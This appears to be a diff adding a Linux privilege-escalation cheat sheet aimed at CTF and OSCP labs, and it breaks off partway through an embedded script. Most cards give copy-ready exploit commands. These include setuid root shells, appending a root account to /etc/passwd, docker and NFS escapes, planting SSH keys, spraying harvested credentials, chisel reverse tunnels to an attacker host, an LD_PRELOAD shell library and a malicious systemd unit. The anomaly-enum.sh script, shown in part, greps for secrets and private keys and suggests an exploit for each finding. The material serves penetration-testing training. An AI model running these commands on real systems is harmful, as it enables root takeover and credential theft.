+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># cap_setuid on python:</span>
+python3 -c 'import os;os.setuid(0);os.system("/bin/sh")'
+<span class="tok-c"># cap_dac_read_search: read any file, e.g. /etc/shadow</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">Capabilities split root's power into pieces. cap_setuid lets a process set its own UID to 0. cap_dac_read_search bypasses read checks so you harvest hashes and keys. Neither shows up in a SUID scan.</p></div>
+  </div>
+
+  <div class="card" id="t-passwd">
+    <h3><span class="n">09</span> Writable /etc/passwd <span class="tag green">instant</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>ls -l /etc/passwd   <span class="tok-c"># look for a w bit</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code>openssl passwd -1 -salt x pass
+echo 'r00t:&lt;HASH&gt;:0:0:root:/root:/bin/bash' &gt;&gt; /etc/passwd
+su r00t</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">Root is UID 0 and nothing more. A line with <code>0:0</code> and a hash you control is a second root account. A hash in field two means you never touch /etc/shadow.</p></div>
+  </div>
+
+  <div class="card" id="t-nfs">
+    <h3><span class="n">10</span> NFS no_root_squash <span class="tag purple">needs own box</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>showmount -e TARGET
+cat /etc/exports   <span class="tok-c"># look for no_root_squash</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># on YOUR box, as root:</span>
+mount -o rw TARGET:/share /mnt
+cp /bin/bash /mnt/rb; chmod +s /mnt/rb
+<span class="tok-c"># on the target:</span>
+/share/rb -p</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">no_root_squash keeps your client root identity on the share. A binary you create there lands owned by root with the SUID bit, so running it on the target gives root.</p></div>
+  </div>
+
+  <div class="card" id="t-group">
+    <h3><span class="n">11</span> Group membership <span class="tag green">quick win</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>id   <span class="tok-c"># docker / lxd / disk / adm</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># docker group:</span>
+docker run -v /:/mnt --rm -it alpine chroot /mnt sh
+<span class="tok-c"># disk group: read the raw device</span>
+debugfs /dev/sda1</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">These groups hand you a tool that itself runs as, or talks to, root. The docker daemon mounts the whole host filesystem into a container you control.</p></div>
+  </div>
+
+  <div class="card" id="t-ssh">
+    <h3><span class="n">12</span> SSH keys <span class="tag blue">stable shell</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>find / -name 'id_rsa' -o -name 'id_ed25519' 2&gt;/dev/null
+ls -l /root/.ssh/authorized_keys</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># found key:</span>
+chmod 600 key; ssh -i key root@TARGET
+<span class="tok-c"># writable authorized_keys:</span>
+echo 'ssh-ed25519 AAAA... you' &gt;&gt; /root/.ssh/authorized_keys</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">authorized_keys is the access list for an account. A readable private key or a writable authorized_keys is access to its owner. Keys are reused and rarely rotated.</p></div>
+  </div>
+
+  <div class="card" id="t-creds">
+    <h3><span class="n">14</span> Local credential hunt <span class="tag yellow">most missed</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code><span class="tok-c"># app configs almost always hold a DB password:</span>
+cat /var/www/**/wp-config.php /var/www/**/config*.php 2&gt;/dev/null
+find / \( -name '.env' -o -name '*.conf' -o -name 'settings.py' \) 2&gt;/dev/null
+grep -riE 'password|passwd|secret|api_?key|token|DB_' \
+     /var/www /opt /etc /home /srv 2&gt;/dev/null | grep -v Binary
+<span class="tok-c"># history, mail, backups, and already-dumped DBs:</span>
+cat /home/*/.*history /root/.*history 2&gt;/dev/null
+ls -la /var/backups /var/mail /opt /tmp /var/tmp 2&gt;/dev/null
+find / \( -name '*.bak' -o -name '*.old' -o -name '*.sql' \) 2&gt;/dev/null</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># take every cred you find and spray it at every surface:</span>
+su root            <span class="tok-c"># reuse is the #1 intended path (e.g. HTB Delivery)</span>
+su &lt;otheruser&gt;     <span class="tok-c"># lateral first, then privesc from there</span>
+ssh user@TARGET    <span class="tok-c"># a web/app password often IS the SSH password</span>
+<span class="tok-c"># log into the DB the config pointed at and dump the users table:</span>
+mysql -u root -p'FOUND_PW' -e 'select user,authentication_string from mysql.user;'
+mysql -u root -p'FOUND_PW' &lt;appdb&gt; -e 'select * from users;'</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">LinPEAS prints hundreds of config lines and the one that matters scrolls past, so keep a credential ledger instead. Every password, hash, key and username goes on a list, and each one gets tried as root, as other users, on SSH, and in every local service. Reuse across contexts, an admin login that is also the SSH password, a DB password that is also a Linux account password, is the most common intended path. It has no exploit, just the habit of trying what you already found.</p></div>
+  </div>
+
+  <div class="card" id="t-services">
+    <h3><span class="n">15</span> Local-only services + tunnel <span class="tag yellow">most missed</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>ss -tlnp 2&gt;/dev/null || netstat -tlnp 2&gt;/dev/null
+ss -xlp            <span class="tok-c"># unix sockets: mysql.sock, docker.sock, redis.sock</span>
+<span class="tok-c"># anything on 127.0.0.1 your external nmap could never reach:</span>
+<span class="tok-c"># 3306 mysql  5432 postgres  6379 redis  27017 mongo  11211 memcached</span>
+<span class="tok-c"># 8080/8000/9000 internal admin panel  25/110 mail</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># talk to it locally first (it may run as root / need no auth):</span>
+mysql -u root -p ; redis-cli ; psql -U postgres
+redis-cli &gt; config set dir /root/.ssh &rarr; write authorized_keys
+<span class="tok-c"># or forward it to your box and hit it with the web playbook:</span>
+ssh -L 9000:127.0.0.1:9000 user@TARGET      <span class="tok-c"># if you have SSH</span>
+./chisel server -p 8000 --reverse            <span class="tok-c"># attacker, no SSH</span>
+./chisel client ATTACKER:8000 R:3306:127.0.0.1:3306   <span class="tok-c"># target</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">A service bound to <code>127.0.0.1</code> was hidden from the network on purpose, so it is often the unauthenticated, root-owned target the box was built around. Local MySQL and Redis frequently run as root with no password, and an internal web panel is just the web sheet applied through a tunnel. Nothing in a remote scan shows you this, which makes <code>ss -tlnp</code> a required step rather than an optional one.</p></div>
+  </div>
+
+  <div class="card" id="t-systemd">
+    <h3><span class="n">16</span> systemd units / timers <span class="tag blue">modern cron</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>systemctl list-timers --all
+<span class="tok-c"># writable unit file, or a writable ExecStart target:</span>
+find /etc/systemd /lib/systemd /run/systemd -writable 2&gt;/dev/null
+grep -rE 'ExecStart' /etc/systemd/system 2&gt;/dev/null</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># writable .service: point ExecStart at your payload, then:</span>
+[Service]
+ExecStart=/bin/bash -c 'cp /bin/bash /tmp/rb; chmod +s /tmp/rb'
+systemctl restart &lt;unit&gt;   <span class="tok-c"># or wait for its timer</span>
+/tmp/rb -p</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">Timers are the modern replacement for cron and are not in <code>/etc/crontab</code>, so a crontab-only check misses them. A unit runs as root (or its <code>User=</code>), so a writable unit file, or a writable script/binary any <code>ExecStart</code> calls, is root code execution. <code>list-timers</code> also shows you the schedule, which beats guessing with pspy.</p></div>
+  </div>
+
+  <div class="card" id="t-ld">
+    <h3><span class="n">17</span> LD_PRELOAD / library hijack <span class="tag blue">chains sudo/SUID</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>sudo -l | grep -i 'env_keep.*LD_'        <span class="tok-c"># preserved env</span>
+ldd /path/to/suidbin                      <span class="tok-c"># libs it loads</span>
+<span class="tok-c"># a writable dir earlier in the library search path, or a missing .so:</span>
+find / -name '*.so*' -writable 2&gt;/dev/null</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># LD_PRELOAD kept in sudo env_keep:</span>
+echo 'void _init(){setgid(0);setuid(0);system("/bin/sh");}' &gt; x.c
+gcc -shared -fPIC -nostartfiles x.c -o /tmp/x.so
+sudo LD_PRELOAD=/tmp/x.so &lt;allowed_cmd&gt;
+<span class="tok-c"># or drop a malicious copy of a .so a root binary loads by search path</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">The dynamic linker loads your library into the target process before <code>main()</code>, so your <code>_init</code> runs with its privileges. It fires whenever an env var survives into a root process (<code>env_keep</code>) or a root binary resolves a library from a directory or filename you control. Same idea as PATH hijack, one layer lower, and easy to miss because it needs no SUID bit of your own.</p></div>
+  </div>
+
+  <div class="card" id="t-hashes">
+    <h3><span class="n">18</span> Readable hashes → crack <span class="tag blue">offline</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>ls -l /etc/shadow /etc/passwd        <span class="tok-c"># shadow readable? rare but game over</span>
+ls -la /var/backups 2&gt;/dev/null      <span class="tok-c"># shadow.bak, passwd.bak</span>
+<span class="tok-c"># app hashes from the DB users table (see card 14)</span>
+<span class="tok-c"># cap_dac_read_search on a binary reads shadow without being root (card 08)</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code>unshadow passwd.bak shadow.bak &gt; crack.txt
+john --wordlist=/usr/share/wordlists/rockyou.txt crack.txt
+hashcat -m 1800 hashes.txt rockyou.txt   <span class="tok-c"># 1800 = sha512crypt</span>
+<span class="tok-c"># cracked root/user pw -> su / ssh (feeds the credential ledger)</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">You rarely read <code>/etc/shadow</code> directly, but a world-readable <code>/var/backups/shadow.bak</code>, a hash in an app's users table, or a <code>cap_dac_read_search</code> binary hands you the hash anyway. Cracking is offline and off the box, so it costs nothing and never trips a lockout. A cracked password usually unlocks several accounts, so it loops straight back into the credential hunt.</p></div>
+  </div>
+
+  <div class="card" id="t-kernel">
+    <h3><span class="n">13</span> Kernel exploit <span class="tag red">last resort</span></h3>
+    <div class="row"><span class="chip find">FIND</span>
+      <div class="cmd"><code>uname -r
+searchsploit linux kernel &lt;version&gt;</code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip go">EXPLOIT</span>
+      <div class="cmd"><code><span class="tok-c"># match a known-reliable PoC, then:</span>
+gcc exploit.c -o e &amp;&amp; ./e
+<span class="tok-c"># Dirty COW, Dirty Pipe, PwnKit (CVE-2021-4034)</span></code><button class="copy">copy</button></div></div>
+    <div class="row"><span class="chip why">WHY</span>
+      <p class="why-text">A kernel bug beats every permission model. It is last because it can panic the box, which on the OSCP exam costs you the machine until a reset. Reaching for it early usually means you under-enumerated.</p></div>
+  </div>
+
+</div>
+
+<style>
+.auto{background:var(--panel);border:1px solid var(--line);border-radius:12px;padding:16px 18px}
+.auto p{color:var(--dim);font-size:13.5px}
+.auto .run{font-family:var(--mono);color:var(--accent)}
+.auto table{width:100%;border-collapse:collapse;margin:14px 0;font-size:13px}
+.auto th,.auto td{text-align:left;padding:9px 11px;border-bottom:1px solid var(--line);vertical-align:top}
+.auto th{color:var(--dim);font-weight:600;font-size:11px;letter-spacing:.4px;text-transform:uppercase}
+.auto tbody tr:hover{background:#161d2b}
+.auto td b{color:var(--ink);font-family:var(--mono)}
+details{margin-top:12px;border:1px solid var(--line);border-radius:10px;background:var(--code)}
+summary{cursor:pointer;padding:11px 13px;font-family:var(--mono);font-size:13px;color:var(--accent2);user-select:none}
+summary:hover{color:var(--ink)}
+details[open] summary{border-bottom:1px solid var(--line)}
+.scriptwrap{position:relative}
+.scriptwrap pre{margin:0;border-radius:0 0 10px 10px;max-height:460px;overflow:auto;padding:11px}
+.scriptwrap pre code{font-family:var(--mono);font-size:12.5px;color:var(--cmdink);white-space:pre}
+.scriptwrap .copy{top:12px;right:12px}
+.manual{font-size:12.5px;color:var(--dim);border-left:3px solid var(--t-yellow);padding:7px 12px;margin:12px 0 2px;background:#1a160a;border-radius:0 6px 6px 0}
+</style>
+<h2 class="sec" id="auto">Automation <span style="font-weight:400;font-size:13px;color:var(--dim)">(optional)</span></h2>
+<p class="sub">The flowchart above is the manual drill and always works. This script runs the same checks in one pass and leans on the package database to flag what does not belong on a stock install.</p>
+<div class="auto">
+  <p>The script has two modes. Run the first <b>on the target</b>, the second <b>on your own box</b> once you have a LinPEAS dump.</p>
+  <p><span class="run">bash anomaly-enum.sh | tee loot.txt</span> &nbsp; <b>enum mode</b> runs the anomaly checks as your low-priv user on the target.</p>
+  <p><span class="run">bash anomaly-enum.sh --parse linpeas.txt</span> &nbsp; <b>interpret mode</b> reads a saved LinPEAS dump, lifts the handful of high-signal findings, ranks them, and prints an exploitation suggestion for each so you stop scrolling and start exploiting.</p>
+  <p>Generic scanners match known-bad signatures, so a custom binary or a one-off misconfig has no signature and gets buried. Enum mode asks a different question, <span style="color:var(--ink)">what here differs from a clean install of this exact distro</span>, which on a CTF box is usually the planted path itself. Interpret mode solves the opposite problem. LinPEAS finds plenty but drowns it in thousands of lines, so this lifts its own 95% and 99% flags and the cred, service, sudo and cap hits to the top and says what to do with each.</p>
+  <table>
+    <thead><tr><th>Check</th><th>What it surfaces</th></tr></thead>
+    <tbody>
+      <tr><td><b>unowned SUID/SGID</b></td><td>asks the package DB who owns each binary. One that no package owns was placed by a human, the custom-binary vector</td></tr>
+      <tr><td><b>dpkg -V / rpm -Va</b></td><td>files whose contents differ from what the package shipped, so tampered sudoers, cron scripts and binaries</td></tr>
+      <tr><td><b>writable sensitive paths</b></td><td>/etc/passwd, sudoers.d, cron dirs, PATH dirs and authorized_keys you can write</td></tr>
+      <tr><td><b>caps, sudo, groups</b></td><td>cap_setuid, NOPASSWD, LD_PRELOAD in env_keep, and root-equivalent groups</td></tr>
+    </tbody>
+  </table>
+  <p style="font-size:12.5px">Confirm every <span style="color:var(--t-red)">[!]</span> line by hand against its card above. Unowned or modified means worth a look, not confirmed. Package databases have quirks, so a legitimately placed file still needs you to run the actual exploit.</p>
+  <p style="font-size:12.5px">The two modes are complementary. Use LinPEAS for breadth, <code>pspy</code> for time-based cron, enum mode as the what-does-not-belong filter, and <code>--parse</code> to make the LinPEAS dump readable. A typical run is LinPEAS first, then <code>--parse</code> its output, then work the ranked list, then fall back to enum mode and the manual cards for anything it did not surface.</p>
+  <div class="manual">Prefer to stay manual? Ignore this section entirely. Every command the script runs is already on a card above, one at a time.</div>
+  <details>
+    <summary>&#9654; View / copy anomaly-enum.sh</summary>
+    <div class="scriptwrap">
+      <button class="copy" data-target="scriptbox">copy</button>
+      <pre><code id="scriptbox">#!/usr/bin/env bash
+#
+# anomaly-enum.sh  --  high-signal Linux privesc tooling for CTF / OSCP / CPTS
+#
+# TWO MODES:
+#   1. ENUM MODE   (run ON THE TARGET as your low-priv user)
+#        bash anomaly-enum.sh
+#        bash anomaly-enum.sh | tee loot.txt
+#      Philosophy: don't match known-bad signatures (LinPEAS already does that).
+#      Surface what is *out of place* vs a stock install of this distro, using
+#      the package database as a ground-truth baseline. On a CTF/OSCP box the
+#      thing that doesn't belong is almost always the intended path.
+#
+#   2. INTERPRET MODE  (run ON YOUR OWN BOX against a saved LinPEAS dump)
+#        linpeas.sh -a | tee linpeas.txt      # on target, capture WITH colour
+#        bash anomaly-enum.sh --parse linpeas.txt
+#      LinPEAS finds plenty but buries it in thousands of lines. This reads the
+#      dump, lifts the handful of high-signal findings (its own 95%/99% markers,
+#      sudo, SUID, caps, creds, writable paths, groups, keys, kernel), RANKS
+#      them cheapest-and-safest first, and prints a concrete exploitation
+#      suggestion for each so you stop scrolling and start exploiting.
+#
+# Safe + read-only in both modes. Enum mode writes nothing to the target.
+# Legal: only run against systems you are authorised to test (HTB/PG labs,
+# your own VMs, or an engagement with written permission).
+
+export LC_ALL=C
+RED=$'\e[31m'; YEL=$'\e[33m'; GRN=$'\e[32m'; CYN=$'\e[36m'; BOLD=$'\e[1m'; RST=$'\e[0m'
+if [ ! -t 1 ]; then RED=; YEL=; GRN=; CYN=; BOLD=; RST=; fi
+
+hdr()  { printf '\n%s==== %s ====%s\n' "$CYN$BOLD" "$1" "$RST"; }
+flag() { printf '%s[!]%s %s\n' "$RED$BOLD" "$RST" "$1"; }   # investigate this
+note() { printf '%s[*]%s %s\n' "$YEL" "$RST" "$1"; }        # context
+ok()   { printf '%s[+]%s %s\n'  "$GRN" "$RST" "$1"; }       # informational
+# exploitation suggestion used by interpret mode
+sugg() { printf '    %s&gt;&gt;%s %s\n' "$GRN$BOLD" "$RST" "$1"; }
+
+usage() {
+  cat &lt;&lt;EOF
+anomaly-enum.sh -- Linux privesc enumeration + LinPEAS interpreter
+
+  bash anomaly-enum.sh                 run anomaly enumeration on the TARGET
+  bash anomaly-enum.sh | tee loot.txt  ...and save a copy
+  bash anomaly-enum.sh --parse FILE    interpret a saved LinPEAS dump (on your box)
+  bash anomaly-enum.sh -h | --help     this message
+
+Capture a LinPEAS dump for --parse with:  linpeas.sh -a | tee linpeas.txt
+EOF
+}
+
+# ===========================================================================
+#  INTERPRET MODE  --  read + rank + explain a LinPEAS dump
+# ===========================================================================
+parse_linpeas() {
+  local src="$1"
+  if [ ! -r "$src" ]; then
+    printf '%s[x]%s cannot read "%s"\n' "$RED" "$RST" "$src"; exit 1
+  fi
+  # Normalise to a clean working copy. The 95%/99% confidence tokens LinPEAS
+  # prints are plain ASCII and survive this, so we keep that signal.
+  #   1) strip real ANSI escape sequences (ESC [ ... letter)
+  #   2) strip orphaned CSI codes left as literal text ([1;31m etc.)
+  #   3) drop the box-drawing header glyphs (non-ASCII under LC_ALL=C)
+  local clean; clean=$(mktemp)
+  sed -r -e 's/\x1B\[[0-9;?]*[A-Za-z]//g' \
+         -e 's/\[[0-9;]*m//g' \
+         -e 's/[^[:print:][:space:]]//g' "$src" &gt; "$clean"
+
+  printf '%s\n' "$CYN$BOLD=============================================================="
+  printf ' LinPEAS interpreter  --  %s\n' "$src"
+  printf '==============================================================%s\n' "$RST"
+  note "Findings ranked cheapest/safest first. Each &gt;&gt; is a suggested next step."
+  note "Confirm every item against GTFOBins / HackTricks before firing."
+
+  local HITS=0
+  gi() { grep -iaE "$1" "$clean" 2&gt;/dev/null; }   # grep clean dump, case-insens
+
+  # ---- 0. LinPEAS's own high-confidence vectors (its 95%/99% red flags) -----
+  hdr "0. LINPEAS HIGH-CONFIDENCE FLAGS  (its own 95% / 99% markers)"
+  local hiconf
+  hiconf=$(grep -aE '99%|95%' "$clean" | grep -viE 'cpu|%\)' | sort -u)
+  if [ -n "$hiconf" ]; then
+    printf '%s\n' "$hiconf" | sed 's/^/    /'
+    sugg "These are LinPEAS's strongest guesses -- triage them first."
+    HITS=$((HITS+1))
+  else
+    note "No 95%/99% markers (dump may have been captured without -a or colour)."
+  fi
+  # CVE callouts anywhere in the dump
+  local cves
+  cves=$(grep -oaE 'CVE-[0-9]{4}-[0-9]{3,7}' "$clean" | sort -u | tr '\n' ' ')
+  [ -n "$cves" ] &amp;&amp; { note "CVEs mentioned in dump: $cves"; sugg "searchsploit each; prefer a reliable PoC over the first hit."; }
+
+  # ---- 1. Groups (root-equivalent) ----------------------------------------
+  hdr "1. GROUP MEMBERSHIP"
+  local gline; gline=$(grep -aiE '^(id|uid=)' "$clean" | head -1)
+  [ -n "$gline" ] &amp;&amp; printf '    %s\n' "$gline"
+  local g
+  for g in docker lxd lxc disk adm shadow sudo wheel; do
+    if printf '%s' "$gline" | grep -qiw "$g"; then
+      case "$g" in
+        docker) flag "in 'docker' group"; sugg "docker run -v /:/mnt --rm -it alpine chroot /mnt sh";;
+        lxd|lxc) flag "in '$g' group"; sugg "import an alpine image, init a privileged container, mount / into it (lxd-privesc)";;
+        disk)   flag "in 'disk' group"; sugg "debugfs /dev/sda1  -&gt; read/write any file incl /etc/shadow";;
+        adm)    flag "in 'adm' group"; sugg "read /var/log/* for creds, auth events, and app secrets";;
+        shadow) flag "in 'shadow' group"; sugg "cat /etc/shadow -&gt; crack with hashcat -m 1800";;
+        sudo|wheel) flag "in '$g' group"; sugg "you likely have sudo rights -- see section 2";;
+      esac
+      HITS=$((HITS+1))
+    fi
+  done
+
+  # ---- 2. Sudo (rights + version) -----------------------------------------
+  hdr "2. SUDO"
+  # sudo version -&gt; known universal-root CVEs
+  local sver
+  sver=$(grep -aiE 'sudo version' "$clean" | grep -oE '[0-9]+\.[0-9]+\.[0-9]+[a-z0-9]*' | head -1)
+  if [ -n "$sver" ]; then
+    note "sudo version $sver"
+    # Baron Samedit affects &lt; 1.9.5p2
+    if printf '%s\n1.9.5p2\n' "$sver" | sort -V | head -1 | grep -qx "$sver" &amp;&amp; [ "$sver" != "1.9.5p2" ]; then
+      flag "sudo $sver &lt; 1.9.5p2 -- Baron Samedit (CVE-2021-3156), needs NO sudo rights"
+      sugg "git clone github.com/worawit/CVE-2021-3156; make; ./sudo-hax-me-a-sandwich"
+      HITS=$((HITS+1))
+    fi
+  fi
+  local sudol
+  sudol=$(awk '/Checking.*sudo|sudo -l|Matching Defaults|may run the following/{f=1} f{print} /^$/{if(f)c++} c&gt;3{f=0}' "$clean" | head -40)
+  if grep -aiqE 'NOPASSWD|\(ALL|\(root' "$clean"; then
+    grep -aiE 'NOPASSWD|\(ALL.*ALL\) ALL|\(root\)|env_keep' "$clean" | sort -u | sed 's/^/    /'
+    grep -aiq '(ALL.*: *ALL.*) *ALL' "$clean" &amp;&amp; { flag "full sudo (ALL:ALL) ALL"; sugg "sudo su -   # straight to root"; }
+    grep -aiq 'NOPASSWD' "$clean" &amp;&amp; { flag "NOPASSWD entries"; sugg "match each allowed binary on GTFOBins (e.g. sudo vim -c ':!/bin/sh')"; }
+    grep -aiqE 'env_keep.*LD_(PRELOAD|LIBRARY)' "$clean" &amp;&amp; { flag "LD_PRELOAD/LD_LIBRARY kept via env_keep"; sugg "compile x.so with _init() setuid(0); sudo LD_PRELOAD=/tmp/x.so &lt;allowed_cmd&gt;"; }
+    HITS=$((HITS+1))
+  else
+    note "No obvious sudo rights parsed (may need a password to list)."
+  fi
+
+  # ---- 3. SUID binaries (map to GTFOBins) ---------------------------------
+  hdr "3. SUID BINARIES  (exploitable ones mapped to GTFOBins)"
+  # Pull plausible SUID paths out of the dump.
+  local suids
+  suids=$(grep -aoE '/[A-Za-z0-9_./-]+' "$clean" | grep -E '/(bin|sbin|usr)/' \
+          | grep -vE '\.(so|so\.[0-9]|conf|log|txt|md|list)$' | sort -u)
+  local found_suid=0 b base
+  for b in $suids; do
+    base=$(basename "$b")
+    case "$base" in
+      find)              echo "    $b"; sugg "$b . -exec /bin/sh -p \\; -quit"; found_suid=1;;
+      bash|dash|sh)      echo "    $b"; sugg "$b -p"; found_suid=1;;
+      nmap)              echo "    $b"; sugg "echo 'os.execute(\"/bin/sh\")' &gt;x; $b --script=x   (old: --interactive)"; found_suid=1;;
+      vim|vim.basic|rvim) echo "    $b"; sugg "$b -c ':py3 import os; os.execl(\"/bin/sh\",\"sh\",\"-pc\",\"reset;exec sh -p\")'"; found_suid=1;;
+      less|more|man)     echo "    $b"; sugg "$b /etc/profile  then type: !/bin/sh"; found_suid=1;;
+      awk|gawk|mawk)     echo "    $b"; sugg "$b 'BEGIN{system(\"/bin/sh\")}'"; found_suid=1;;
+      perl)              echo "    $b"; sugg "$b -e 'use POSIX; setuid(0); exec \"/bin/sh\";'"; found_suid=1;;
+      python*|php|ruby|lua|node) echo "    $b"; sugg "SUID interpreter -&gt; setuid(0)+exec /bin/sh (see GTFOBins $base)"; found_suid=1;;
+      env)               echo "    $b"; sugg "$b /bin/sh -p"; found_suid=1;;
+      cp)                echo "    $b"; sugg "overwrite /etc/passwd with a 0:0 line you control"; found_suid=1;;
+      dd)                echo "    $b"; sugg "dd to overwrite /etc/passwd or a root-run script"; found_suid=1;;
+      tar)               echo "    $b"; sugg "tar checkpoint action (GTFOBins) or wildcard injection"; found_suid=1;;
+      cat|head|base64|base32) echo "    $b"; sugg "read root-only files: $base /etc/shadow (then crack)"; found_suid=1;;
+      systemctl)         echo "    $b"; sugg "write a unit with ExecStart=your payload; $b link/enable/start it"; found_suid=1;;
+      nano|ed)           echo "    $b"; sugg "edit /etc/passwd or /etc/sudoers directly (GTFOBins $base)"; found_suid=1;;
+    esac
+  done
+  if [ "$found_suid" = 0 ]; then
+    note "No classic GTFOBins SUID names seen. Scan the SUID list for an UNKNOWN/custom binary;"
+    note "a custom SUID that calls a bare command -&gt; PATH hijack. (enum mode flags unowned ones.)"
+  fi
+
+  # ---- 4. Capabilities -----------------------------------------------------
+  hdr "4. CAPABILITIES"
+  local caps
+  caps=$(grep -aiE 'cap_(setuid|setgid|dac_read_search|dac_override|sys_admin|sys_ptrace|chown)' "$clean" | sort -u)
+  if [ -n "$caps" ]; then
+    printf '%s\n' "$caps" | sed 's/^/    /'
+    grep -qi 'cap_setuid' &lt;&lt;&lt;"$caps" &amp;&amp; sugg "cap_setuid: &lt;bin&gt; -c 'import os;os.setuid(0);os.system(\"/bin/sh\")'  (python/perl)"
+    grep -qi 'cap_dac_read_search' &lt;&lt;&lt;"$caps" &amp;&amp; sugg "cap_dac_read_search: read any file -&gt; dump /etc/shadow and SSH keys"
+    grep -qi 'cap_dac_override' &lt;&lt;&lt;"$caps" &amp;&amp; sugg "cap_dac_override: write any file -&gt; add a 0:0 line to /etc/passwd"
+    HITS=$((HITS+1))
+  else
+    note "No dangerous file capabilities seen."
+  fi
+
+  # ---- 5. Writable sensitive paths ----------------------------------------
+  hdr "5. WRITABLE SENSITIVE FILES / DIRS  (write = control)"
+  local w=0
+  grep -aiqE '/etc/passwd.*(writ|[^r]w[^x])' "$clean" &amp;&amp; { flag "/etc/passwd looks writable"; sugg "echo 'r00t:\$(openssl passwd pass):0:0::/root:/bin/bash' &gt;&gt; /etc/passwd; su r00t"; w=1; }
+  grep -aiqE 'writable.*/etc/(sudoers|cron)|/etc/(sudoers|cron).*writable' "$clean" &amp;&amp; { flag "writable sudoers/cron path"; sugg "drop a NOPASSWD rule or a root cron payload"; w=1; }
+  grep -aiqE 'writable.*\.(service|timer)|/etc/systemd.*writ' "$clean" &amp;&amp; { flag "writable systemd unit/timer"; sugg "set ExecStart= your payload; systemctl restart &lt;unit&gt; (or wait for timer)"; w=1; }
+  grep -aiqE 'you can write.*PATH|writable.*(/usr/local/bin|/usr/bin|/bin)' "$clean" &amp;&amp; { flag "writable dir on PATH"; sugg "PATH hijack: drop a malicious binary named after a bare command a root job calls"; w=1; }
+  [ "$w" = 1 ] &amp;&amp; HITS=$((HITS+1)) || note "No writable sensitive paths parsed (re-check the dump by hand)."
+
+  # ---- 6. Cron -------------------------------------------------------------
+  hdr "6. CRON / SCHEDULED JOBS"
+  local cron
+  cron=$(grep -aiE 'cron|CRONTAB|\* \* \* \*|/etc/cron' "$clean" | grep -viE 'hint|color|ARE' | sort -u | head -15)
+  if [ -n "$cron" ]; then
+    printf '%s\n' "$cron" | sed 's/^/    /'
+    sugg "If a listed script or its dir is writable by you -&gt; overwrite it; it runs as root."
+    sugg "Nothing in cron files? run pspy on the target for time-based jobs LinPEAS can't see."
+    HITS=$((HITS+1))
+  else
+    note "No cron entries parsed -- run pspy on the target to be sure."
+  fi
+
+  # ---- 7. Credentials (the most-buried finding) ---------------------------
+  hdr "7. CREDENTIALS &amp; SECRETS  (LinPEAS buries these -- build a ledger)"
+  local creds
+  creds=$(grep -aiE 'password|passwd|pwd|secret|api[_-]?key|token|DB_PASS|mysql.*-p|BEGIN .*PRIVATE KEY|\.env' "$clean" \
+          | grep -aivE 'no password|password aging|passwd file|not found|PASSWD\)|password-?less|password policy|pam_' \
+          | sort -u | head -40)
+  if [ -n "$creds" ]; then
+    printf '%s\n' "$creds" | sed 's/^/    /'
+    sugg "Add every value to a credential ledger, then TRY EACH ONE on:"
+    sugg "  su root / su &lt;user&gt;  |  ssh user@TARGET  |  the local DB  |  other web logins / vhosts"
+    sugg "Reuse across contexts (app pw == SSH pw == root pw) is the #1 intended path."
+    HITS=$((HITS+1))
+  else
+    note "No obvious secrets parsed. Grep the raw dump for the app's own config keys."
+  fi
+  # SSH private keys specifically
+  grep -aiqE 'BEGIN (OPENSSH|RSA|EC|DSA) PRIVATE KEY|id_rsa|id_ed25519|authorized_keys' "$clean" &amp;&amp; {
+    flag "SSH key material referenced"
+    sugg "readable private key -&gt; chmod 600 key; ssh -i key user@TARGET"
+    sugg "writable authorized_keys -&gt; append your own pubkey"
+    HITS=$((HITS+1))
+  }
+
+  # ---- 8. Local-only services ---------------------------------------------
